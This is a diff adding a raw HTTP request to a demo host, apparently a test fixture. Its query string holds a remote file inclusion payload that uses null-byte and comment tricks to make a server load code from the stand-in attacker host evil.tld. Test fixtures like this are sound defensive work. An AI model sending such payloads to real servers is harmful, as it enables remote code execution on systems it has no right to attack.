@@ -1,0 +1,4 @@
+GET /a?id=/*%00*/lang%3Dhttp://evil.tld/lang.php HTTP/1.1
+Host: demo.example.com
+Connection: close
+
